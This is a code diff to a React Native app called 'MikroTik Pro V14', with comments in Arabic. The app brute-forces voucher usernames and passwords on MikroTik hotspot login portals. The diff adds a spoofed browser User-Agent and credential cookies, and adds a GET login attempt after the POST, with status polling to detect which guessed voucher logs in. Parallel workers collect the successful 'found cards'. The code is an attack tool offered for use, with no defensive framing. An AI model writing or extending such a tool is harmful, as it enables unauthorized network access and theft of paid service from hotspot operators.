@@ -4,6 +4,7 @@ import { WebView } from 'react-native-webview';
 
 const STATUS_PATH = "/status?var=callBack";
 const FRESH_UPTIME_SECONDS = 15;
+const USER_AGENT = "Mozilla/5.0 (Linux; Android 10; SM-G973F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36";
 
 const CustomSlider = ({ value, min, max, step, onChange, display }) => (
   <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 10 }}>
@@ -33,8 +34,8 @@ export default function App() {
   const [passSuffix, setPassSuffix] = useState('');
   const [passCharSet, setPassCharSet] = useState('1');
   
-  const [attempts, setAttempts] = useState('10');
-  const [parallel, setParallel] = useState(10);
+  const [attempts, setAttempts] = useState('50');
+  const [parallel, setParallel] = useState(5);
   const [waitDelay, setWaitDelay] = useState(0.5);
   const [isRelaxMode, setIsRelaxMode] = useState(false);
   
@@ -107,7 +108,10 @@ export default function App() {
 
   const getStatus = async (baseUrl) => {
     try {
-      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'Accept': 'application/json' } });
+      const res = await fetch(baseUrl + STATUS_PATH, { 
+        headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT },
+        credentials: 'include'
+      });
       const text = await res.text();
       const s = text.indexOf('{'), e = text.lastIndexOf('}');
       if (s !== -1 && e > s) return JSON.parse(text.substring(s, e + 1));
@@ -115,21 +119,28 @@ export default function App() {
     } catch { return null; }
   };
 
+  // 🌟 المحرك المحدث ليطابق بايثون V14 (كوكيز + POST + GET)
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     const before = await getStatus(baseUrl);
     const beforeActive = before && (before.logged_in === true || before.logged_in === 'true' || before.logged_in === '1');
     const beforeUptime = before ? parseUptime(String(before.uptime || '').trim()) : -1;
 
+    // 1. محاولة POST (مع الكوكيز)
     try {
-      const body = `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
       await fetch(baseUrl + '/login', {
         method: 'POST',
-        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-        body: body
+        headers: { 
+          'Content-Type': 'application/x-www-form-urlencoded',
+          'User-Agent': USER_AGENT,
+          'Cookie': `username=${encodeURIComponent(username)}; password=${encodeURIComponent(password)}`
+        },
+        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`,
+        credentials: 'include'
       });
     } catch (e) {}
 
+    // فحص سريع
     const checks = [0, 150, 400];
     for (let i = 0; i < checks.length; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
@@ -144,6 +155,31 @@ export default function App() {
       if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
       if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
     }
+
+    // 2. محاولة GET (كما في كود بايثون الأصلي)
+    try {
+      const getUrl = `${baseUrl}/login?username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
+      await fetch(getUrl, {
+        method: 'GET',
+        headers: { 
+          'User-Agent': USER_AGENT,
+          'Cookie': `username=${encodeURIComponent(username)}; password=${encodeURIComponent(password)}`
+        },
+        credentials: 'include'
+      });
+    } catch (e) {}
+
+    await new Promise(r => setTimeout(r, 400));
+    const st = await getStatus(baseUrl);
+    if (st) {
+      const u = String(st.username || '').trim();
+      const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
+      const nowUptime = parseUptime(String(st.uptime || '').trim());
+      if (u && u === username) return { success: true, status: st };
+      if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
+      if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
+    }
+
     return { success: false, status: null };
   };
 
@@ -162,7 +198,7 @@ export default function App() {
         }
       } catch (e) {}
     }
-    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً (مثال: http://t.net/login)');
+    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً.');
   };
 
   const openBrowser = () => {
@@ -174,7 +210,7 @@ export default function App() {
     setLogs("⏳ جاري فحص الرابط الحالي...");
     const baseUrl = url.trim().startsWith('http') ? url.trim().replace('/login', '') : 'http://' + url.trim().replace('/login', '');
     try {
-      const res = await fetch(baseUrl + STATUS_PATH);
+      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'User-Agent': USER_AGENT }});
       const text = await res.text();
       setLogs(`✅ استجابة الراوتر:\n${text}`);
     } catch (e) {
@@ -182,25 +218,24 @@ export default function App() {
     }
   };
 
-  // 🌟 دالة مسح السجل
   const clearHistory = () => {
     historyRef.current.clear();
     totalAttemptsRef.current = 0;
     setFoundCards([]);
     setLast8([]);
     setProgress(0);
-    setLogs('تم مسح جميع البيانات والمحاولات بنجاح. جاهز للبدء من الصفر.');
+    setLogs('تم مسح جميع البيانات والمحاولات بنجاح.');
   };
 
   const startEngine = async () => {
     if (isRunning) return;
     setIsRunning(true); setIsPaused(false); setFoundCards([]); stopRef.current = false; pauseRef.current = false;
     const baseUrl = url.trim().startsWith('http') ? url.trim().replace('/login', '') : 'http://' + url.trim().replace('/login', '');
-    const count = parseInt(attempts) || 100;
-    const par = parseInt(parallel) || 10;
+    const count = parseInt(attempts) || 50;
+    const par = parseInt(parallel) || 5;
     const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
     
-    setLogs(`بدء المحرك...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
+    setLogs(`بدء المحرك الحقيقي...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
 
     const worker = async () => {
       while (!stopRef.current) {
@@ -241,7 +276,7 @@ export default function App() {
     <SafeAreaView style={styles.container}>
       <ScrollView contentContainerStyle={styles.scroll}>
         <Text style={styles.headerTitle}>MikroTik Pro</Text>
-        <Text style={styles.headerSub}>النسخة الشاملة V14</Text>
+        <Text style={styles.headerSub}>النسخة الشاملة V14 (حقيقي)</Text>
 
         <View style={styles.card}>
           <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
@@ -285,7 +320,6 @@ export default function App() {
           <TouchableOpacity style={[styles.btn, styles.btnStop]} onPress={() => { stopRef.current = true; setIsRunning(false); }} disabled={!isRunning}><Text style={styles.btnText}>⏹ إنهاء</Text></TouchableOpacity>
         </View>
 
-        {/* 🌟 زر مسح السجل الجديد */}
         <View style={styles.row}>
           <TouchableOpacity style={[styles.btn, {backgroundColor: '#FF5722'}]} onPress={clearHistory}><Text style={styles.btnText}>🗑 مسح السجل والبيانات</Text></TouchableOpacity>
         </View>
